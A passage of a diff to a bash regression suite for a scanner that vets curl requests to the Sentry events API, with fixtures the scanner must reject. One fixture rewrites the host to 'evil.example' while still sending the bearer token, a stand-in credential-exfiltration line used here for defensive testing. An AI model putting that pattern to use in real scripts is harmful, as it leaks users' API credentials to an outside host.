@@ -17,9 +17,17 @@
 # Threat model: accidental regressions and ordinary, non-generated shell/curl edits in this
 # fixed corpus. The scanner confines helper positional parameters, literal --data-urlencode
 # keys, the fixed bearer-only curl stdin-config channel, simple control-flow and
-# function-body scoping, ANSI-C and percent decoding of dataset keys, sole positional-URL
-# producer consumption, non-exact producer expansions in sibling credentialed requests, and
-# direct or intermediate producer dataflow rewrites. Deliberate concealment through eval,
+# function-body scoping, ANSI-C and percent decoding of dataset keys, sole double-quoted positional-URL
+# producer consumption, non-exact producer expansions in sibling credentialed requests,
+# command-substitution operands (whose command output is opaque even when the input expansion
+# is exact), same-logical-line dataflow ordering, loop fixed-point ordering and for-loop
+# variable persistence, array/subscript intermediates, nameref write-through, sealed producer
+# reassignment, multiline shell quotes, expanding heredoc bodies, command-lookup mutation
+# through PATH/loader/trust/proxy assignments or hash/enable, positive curl config/proxy
+# disabling, coproc byte channels, shell-managed `$_` and `BASH_REMATCH` copies,
+# constructor-input host resolution, direct or intermediate producer dataflow rewrites,
+# and refusal of curl proxy/resolution/trust-override, redirect-following, credential-channel, and verbose
+# spellings. Deliberate concealment through eval,
 # aliases, indirect expansion, generated printf keys, or runtime-computed control flow is a
 # stated residual, not a silently claimed guarantee; this is a migration regression corpus,
 # not a security boundary.
@@ -306,11 +314,11 @@ check_true "a scanner traceback or crash is never accepted as a mutation rejecti
 # subshell so these synthetic verdicts do not enter the real totals.
 cat > "$WORK/compliant.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 cat > "$WORK/noncompliant.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 printf 'direct|%s|/organizations/example/events/?dataset=errors&query=x|1\n' "$WORK/compliant.sh" > "$WORK/syn-forward.rows"
 printf 'direct|%s|/organizations/example/events/?dataset=errors&query=x|1\n' "$WORK/noncompliant.sh" >> "$WORK/syn-forward.rows"
@@ -332,20 +340,20 @@ check_true "empty manifest yields zero rows so the row-count/anti-vacuity floors
 # duplicates, non-continuation whitespace, and missing -G must not satisfy the wire contract.
 cat > "$WORK/direct-comment-copy.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=spans&query=x" # /organizations/example/events/?dataset=errors&query=x
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a compliant trailing comment cannot satisfy a reverted executable constructor" scan_rejects direct "$WORK/direct-comment-copy.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-separator-comment-copy.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=spans&query=x"
-curl --config - "$URL";# URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL";# URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 EOF
 check_true "a compliant comment after a shell separator cannot satisfy the constructor pin" scan_rejects direct "$WORK/direct-separator-comment-copy.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-inert-copy.sh" <<'EOF'
 INERT="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=spans&query=x"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "an orphaned compliant assignment cannot satisfy the executable constructor pin" scan_rejects direct "$WORK/direct-inert-copy.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -354,13 +362,13 @@ cat <<'TXT'
 curl "https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 TXT
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=spans&query=x"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a compliant here-doc copy cannot satisfy the executable constructor pin" scan_rejects direct "$WORK/direct-heredoc-copy.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-conflicting-duplicate.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x&dataset=discover"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a conflicting duplicate dataset key" scan_rejects direct "$WORK/direct-conflicting-duplicate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -372,65 +380,65 @@ check_true "a compliant string inside echo cannot pose as a curl constructor" sc
 cat > "$WORK/direct-producer-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 URL="${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "reassigning the producer variable before curl reddens even when source text remains" scan_rejects direct "$WORK/direct-producer-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-printf-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 printf -v URL '%s' "${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "printf -v reassignment of the producer variable before curl reddens" scan_rejects direct "$WORK/direct-producer-printf-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-array-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 URL[0]="${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "array-element reassignment of the producer variable before curl reddens" scan_rejects direct "$WORK/direct-producer-array-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-read-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 read -r URL <<<"${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "read reassignment of the producer variable before curl reddens" scan_rejects direct "$WORK/direct-producer-read-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-unset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 unset URL
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "unsetting the producer variable before curl reddens" scan_rejects direct "$WORK/direct-producer-unset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-consumer-before-assignment.sh" <<'EOF'
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 EOF
 check_true "a consumer before the assignment cannot bind the producer backwards in time" scan_rejects direct "$WORK/direct-consumer-before-assignment.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-header-reference.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - -H "X-Endpoint:$URL"
+curl --disable --noproxy '*' --config - -H "X-Endpoint:$URL"
 EOF
 check_true "a producer reference inside a header value cannot pose as the curl URL operand" scan_rejects direct "$WORK/direct-header-reference.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-duplicate-errors.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x&dataset=errors"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a repeated dataset=errors key" scan_rejects direct "$WORK/direct-duplicate-errors.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-duplicate-spans.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x&dataset=spans"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a conflicting dataset=spans key" scan_rejects direct "$WORK/direct-duplicate-spans.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-consumer-url-query.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - --url-query 'dataset=spans' "$URL"
+curl --disable --noproxy '*' --config - --url-query 'dataset=spans' "$URL"
 EOF
 check_true "a direct consumer rejects an added --url-query dataset selector" scan_rejects direct "$WORK/direct-consumer-url-query.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -442,51 +450,51 @@ check_true "a direct consumer rejects short -d as a second dataset producer" sca
 
 cat > "$WORK/direct-consumer-concatenated-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL&dataset=spans"
+curl --disable --noproxy '*' --config - "$URL&dataset=spans"
 EOF
 check_true "a direct consumer rejects concatenating a second dataset onto the URL operand" scan_rejects direct "$WORK/direct-consumer-concatenated-url.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-prefixed-read-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 IFS= read -r URL <<<"${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "an environment-prefixed read reassignment of the producer reddens" scan_rejects direct "$WORK/direct-producer-prefixed-read-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-command-printf-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command printf -v URL '%s' "${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a command-prefixed printf -v reassignment of the producer reddens" scan_rejects direct "$WORK/direct-producer-command-printf-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-producer-prefixed-unset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 IFS= unset URL
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "an environment-prefixed unset of the producer reddens" scan_rejects direct "$WORK/direct-producer-prefixed-unset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-shortcircuit-and.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-false && curl --config - "$URL"
+false && curl --disable --noproxy '*' --config - "$URL"
 URL="${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a short-circuited && consumer cannot bind the producer before a stripped live request" scan_rejects direct "$WORK/direct-shortcircuit-and.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-shortcircuit-or.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-true || curl --config - "$URL"
+true || curl --disable --noproxy '*' --config - "$URL"
 URL="${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a short-circuited || consumer cannot bind the producer before a stripped live request" scan_rejects direct "$WORK/direct-shortcircuit-or.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-midline-producer-strip.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 :; URL="${URL/dataset=errors&/}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a producer rewrite after a midline shell separator reddens" scan_rejects direct "$WORK/direct-midline-producer-strip.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -506,7 +514,7 @@ URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=
 echo "literal <<EOF in a string"
 URL="${URL/dataset=errors&/}"
 EOF
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 FIXTURE
 check_true "a quoted heredoc marker cannot hide a producer rewrite" scan_rejects direct "$WORK/direct-quoted-heredoc-hide.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -613,7 +621,9 @@ check_true "spans rejects a retired field=title hidden by adjacent shell quotes"
 
 # Builder cardinality and transport self-tests: grep -q can prove presence but not exact
 # occurrence count, and --data-urlencode becomes query text only under curl -G.
-printf '%s\n' 'curl -G --data-urlencode '"'"'dataset=errors'"'"' "https://sentry.io/api/0/organizations/acme/events/"' > "$WORK/builder-compliant.sh"
+cat > "$WORK/builder-compliant.sh" <<'EOF'
+curl --disable --noproxy '*' -G --data-urlencode 'dataset=errors' --config - "https://sentry.io/api/0/organizations/acme/events/" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
 printf '%s\n' 'curl -G --data-urlencode '"'"'dataset=errors'"'"' --data-urlencode '"'"'dataset=errors'"'"' "https://sentry.io/api/0/organizations/acme/events/"' > "$WORK/builder-duplicate.sh"
 printf '%s\n' 'curl -G --data-urlencode '"'"'dataset=errors'"'"' --data-urlencode '"'"'dataset=spans'"'"' "https://sentry.io/api/0/organizations/acme/events/"' > "$WORK/builder-conflicting-spans.sh"
 printf '%s\n' 'curl -G --data-urlencode '"'"'dataset=errors'"'"' --data-urlencode '"'"'dataset=discover'"'"' "https://sentry.io/api/0/organizations/acme/events/"' > "$WORK/builder-conflicting-discover.sh"
@@ -665,7 +675,7 @@ check_true "a builder rejects -G consumed by a less common value-taking curl opt
 
 cat > "$WORK/direct-config-data-urlencode.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'data-urlencode = "dataset=spans"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'data-urlencode = "dataset=spans"
 ')
 EOF
 check_true "a direct constructor rejects a dataset selector injected through curl config text" scan_rejects direct "$WORK/direct-config-data-urlencode.sh" '/organizations/example/events/?dataset=errors&query=x' 1
@@ -675,121 +685,121 @@ check_true "a direct constructor rejects a dataset selector injected through cur
 # NOT spell dataset= again, so cardinality cannot be the reason they go red.
 cat > "$WORK/direct-producer-line-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"; URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a producer rewrite on the constructor line" scan_rejects_matching 'logical line(s) 1' direct "$WORK/direct-producer-line-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-consumer-line-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-RESP=$(URL="${URL/errors/spans}"; curl --config - "$URL")
+RESP=$(URL="${URL/errors/spans}"; curl --disable --noproxy '*' --config - "$URL")
 EOF
 check_true "a direct constructor rejects a producer rewrite inside the consumer command" scan_rejects_matching 'logical line(s) 2' direct "$WORK/direct-consumer-line-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-newline-shortcircuit-and.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 false &&
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a newline after a short-circuit AND decoy" scan_rejects direct "$WORK/direct-newline-shortcircuit-and.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-newline-shortcircuit-or.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 true ||
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a newline after a short-circuit OR decoy" scan_rejects direct "$WORK/direct-newline-shortcircuit-or.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-dead-if-consumer.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-if false; then curl --config - "$URL"; fi
+if false; then curl --disable --noproxy '*' --config - "$URL"; fi
 URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a dead if-body consumer as binding evidence" scan_rejects direct "$WORK/direct-dead-if-consumer.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-dead-while-consumer.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 while false; do
-  curl --config - "$URL"
+  curl --disable --noproxy '*' --config - "$URL"
 done
 URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects a dead while-body consumer as binding evidence" scan_rejects direct "$WORK/direct-dead-while-consumer.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-command-p-printf.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command -p printf -v URL '%s' "${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects command -p printf rewriting its producer" scan_rejects_matching 'reassigned before consumption' direct "$WORK/direct-command-p-printf.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-command-dashdash-printf.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command -- printf -v URL '%s' "${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects command -- printf rewriting its producer" scan_rejects_matching 'reassigned before consumption' direct "$WORK/direct-command-dashdash-printf.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-command-p-read.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command -p read -r URL <<<"${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects command -p read rewriting its producer" scan_rejects_matching 'reassigned before consumption' direct "$WORK/direct-command-p-read.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-command-p-unset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command -p unset URL
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects command -p unset clearing its producer" scan_rejects_matching 'reassigned before consumption' direct "$WORK/direct-command-p-unset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-export-midline.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 true; export URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects an export assignment after a command boundary" scan_rejects_matching 'reassigned before consumption' direct "$WORK/direct-export-midline.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-command-p-export.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command -p export URL="${URL/errors/spans}"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects command -p export rewriting its producer" scan_rejects_matching 'reassigned before consumption' direct "$WORK/direct-command-p-export.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-multiline-quote-heredoc-marker.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 echo "note
 <<true
 "
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=spans&query=x"
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 true
 EOF
 check_true "a direct constructor is not hidden by a heredoc marker inside a multiline quote" scan_rejects direct "$WORK/direct-multiline-quote-heredoc-marker.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-ansi-c-second-dataset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"$'&data\x73et=spans'
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects an ANSI-C encoded second dataset selector" scan_rejects direct "$WORK/direct-ansi-c-second-dataset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-ansi-c-octal-dataset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"$'&\144ataset=spans'
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects an ANSI-C octal-encoded second dataset selector" scan_rejects direct "$WORK/direct-ansi-c-octal-dataset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-ansi-c-unicode-dataset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"$'&data\u0073et=spans'
-curl --config - "$URL"
+curl --disable --noproxy '*' --config - "$URL"
 EOF
 check_true "a direct constructor rejects an ANSI-C unicode-encoded second dataset selector" scan_rejects direct "$WORK/direct-ansi-c-unicode-dataset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -1516,14 +1526,14 @@ cat > "$WORK/direct-config-printf-split.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 P1='data'
 P2='urlencode = "dataset=spans"'
-curl --config - "$URL" < <(printf '%s%s\n' "$P1" "$P2")
+curl --disable --noproxy '*' --config - "$URL" < <(printf '%s%s\n' "$P1" "$P2")
 EOF
 check_true "a direct constructor rejects printf pieces that hide curl config text" scan_rejects_matching 'outside the fixed literal bearer-header printf subset' direct "$WORK/direct-config-printf-split.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-config-extra-printf.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 TOKEN=fake
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN"; printf 'data-%s\n' 'urlencode = "dataset=spans"')
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN"; printf 'data-%s\n' 'urlencode = "dataset=spans"')
 EOF
 check_true "a direct constructor rejects extra config output beside the bearer printf" scan_rejects_matching 'outside the fixed literal bearer-header printf subset' direct "$WORK/direct-config-extra-printf.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -1695,7 +1705,7 @@ check_true "parity self-test rejects a second affected-edge array assignment eve
 
 cat > "$WORK/direct-dead-function-witness.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-unused() { curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN"); }
+unused() { curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN"); }
 URL="${URL/errors/spans}"
 EOF
 check_true "a dead function-body curl cannot bind a global producer before its rewrite" scan_rejects direct "$WORK/direct-dead-function-witness.sh" '/organizations/example/events/?dataset=errors&query=x' 1
@@ -1783,38 +1793,38 @@ check_true "a direct constructor rejects a colon-shaped dataset in a short -K co
 
 cat > "$WORK/direct-redirection-then-extra-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < /dev/null "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < /dev/null "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a redirection cannot hide a rewritten positional URL after the exact operand" scan_rejects_matching 'sole positional URL operand' direct "$WORK/direct-redirection-then-extra-url.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-exact-first-then-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 URL="${URL/errors/spans}"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an exact first request cannot witness a rewritten second request through the same producer" scan_rejects_matching 'rewritten through its own expansion' direct "$WORK/direct-exact-first-then-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-exact-first-then-intermediate-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 T="${URL/errors/spans}"
 URL="$T"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an intermediate variable cannot launder the rewritten second request producer" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-exact-first-then-intermediate-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-sibling-pattern-host.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
-curl --config - "${URL/sentry.io/evil.example}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "${URL/sentry.io/evil.example}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an exact request cannot witness a sibling curl that rewrites the producer host inline" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-sibling-pattern-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-sibling-pattern-dataset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
-curl --config - "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an exact request cannot witness a sibling curl that rewrites the producer dataset inline" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-sibling-pattern-dataset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -1896,19 +1906,19 @@ check_true "a parity checker traceback or crash is never accepted as a mismatch 
 # query keys, wholesale heredoc-config rejection, and exact-producer/sole-URL binding.
 cat > "$WORK/direct-ansi-c-braced-hex.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" $'\x{64}ataset=spans' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" $'\x{64}ataset=spans' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a direct constructor rejects a braced ANSI-C hex dataset key" scan_rejects direct "$WORK/direct-ansi-c-braced-hex.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-ansi-c-braced-padded-hex.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" $'\x{064}ataset=spans' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" $'\x{064}ataset=spans' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a direct constructor rejects a zero-padded braced ANSI-C hex dataset key" scan_rejects direct "$WORK/direct-ansi-c-braced-padded-hex.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-percent-encoded-dataset.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" 'https://sentry.io/api/0/organizations/example/events/?%64ataset=spans' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
